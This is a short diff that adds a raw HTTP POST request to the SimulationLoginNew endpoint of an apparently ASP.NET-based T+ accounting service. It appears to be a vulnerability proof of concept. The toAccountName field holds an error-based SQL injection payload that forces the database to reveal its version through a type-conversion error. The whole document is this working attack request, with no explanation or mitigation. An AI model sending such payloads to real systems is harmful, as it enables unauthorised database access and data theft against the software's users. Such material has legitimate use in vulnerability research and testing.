@@ -1,0 +1,9 @@
+POST /tplus/GLSyncService.asmx/SimulationLoginNew HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 97
+User-Agent: Mozilla/5.0 (Ubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36
+Connection: close
+Accept-Encoding: gzip
+
+toAccountName=1' AND 1 = CONVERT(int, @@version) --&UserName=&AdminPwd=&currentYear=2025-09-09
